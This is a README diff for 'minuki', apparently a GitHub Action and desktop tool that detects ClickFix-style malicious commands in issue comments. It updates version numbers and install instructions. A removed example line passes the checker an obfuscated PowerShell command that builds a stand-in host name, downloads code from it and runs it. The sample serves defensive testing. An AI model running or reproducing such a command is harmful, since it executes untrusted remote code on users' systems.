@@ -65,7 +65,7 @@ jobs:
       (github.event_name == 'issues' && !contains(fromJSON('["OWNER","MEMBER","COLLABORATOR"]'), github.event.issue.author_association))
     steps:
       - name: Inspect and neutralize ClickFix / malware replies
-        uses: tirion-tools/minuki@v0.3.0
+        uses: tirion-tools/minuki@v0.4.0
         with:
           github-token: ${{ secrets.GITHUB_TOKEN }}
           dry-run: "true"
@@ -87,7 +87,7 @@ Because this workflow never checks out repository or PR code, `pull_request_targ
 | `dry-run` | `"false"` | Report planned actions in the job summary without calling moderation APIs. |
 | `allow-domains` | `""` | Comma- or newline-separated HTTPS addresses for your project's own installer scripts: a domain you own (`mytool.dev`) or a scoped repository path (`raw.githubusercontent.com/acme/tool`, `github.com/acme/tool/releases`). Shared hosts without a path are ignored, as are commit hashes, pull request refs, comment attachments, and HTTP URLs. |
 | `sandbox` | `"true"` | Enable the Tier 2 air-gapped Wasm honey-sandbox (`wasmi` POSIX shell + Boa JS VM) for unresolved dynamic obfuscation (`"false"` runs Tier 1 static analysis only). |
-| `version` | `v0.3.0` | Release tag of the prebuilt Linux binary to download and SHA-256 verify. |
+| `version` | `v0.4.0` | Release tag of the prebuilt Linux binary to download and SHA-256 verify. |
 
 ## Outputs
 
@@ -132,22 +132,20 @@ Actor checks run **only** on flagged non-maintainer comments (zero extra API cal
 
 ## Local CLI & Desktop Protection
 
-Prebuilt Linux and Windows binaries (`minuki-linux-x86_64`, `minuki-guard-linux-x86_64`, `minuki-windows-x86_64.exe`, `minuki-guard-windows-x86_64.exe`) with SHA-256 checksums and SLSA provenance attestations are attached to every release, or build from source with stable Rust 1.88+:
+Prebuilt installers and binaries — **Ubuntu `.deb`** (`minuki_<version>_amd64.deb`), **Windows user-scope installer** (`minuki-<version>-windows-x86_64-setup.exe`), and standalone Linux/Windows binaries — are attached to every release with an **Ed25519-signed release manifest**, SHA-256 checksums, and SLSA build provenance attestations.
 
 ```bash
-cargo install --path crates/minuki-cli
-minuki check 'iex (irm ("s{0}log.{1}" -f "ys","example"))'
-minuki check --document --stdin < comment.md
+# Ubuntu / Debian (.deb)
+sudo apt install ./minuki_0.4.0_amd64.deb
+systemctl --user enable --now minuki-guard.service minuki-update.timer
+minuki install-hooks --bin /usr/bin/minuki
 
-# Local Enter-key terminal hooks (Bash, Zsh, Fish, PowerShell — ~1.5 ms p50)
-minuki install-hooks --shell bash
-
-# Local 100% offline clipboard guard (X11 / Wayland / Windows)
-cargo install --path crates/minuki-guard
-minuki-guard run
+# Check for or apply cryptographically signed updates anytime
+minuki update --check
+minuki update
 ```
 
-See [docs/desktop-guard.md](docs/desktop-guard.md) for `systemd --user` installation (`packaging/linux/install.sh`), Windows Inno Setup (`packaging/windows/minuki.iss`), password-manager exclusions, and GNOME Wayland notes.
+See [docs/desktop-guard.md](docs/desktop-guard.md) for Windows installer setup, user-scope Linux install (`packaging/linux/install.sh`), sandboxed update timers (`minuki install-updater`), password-manager exclusions, and GNOME Wayland notes.
 
 ## Documentation
 
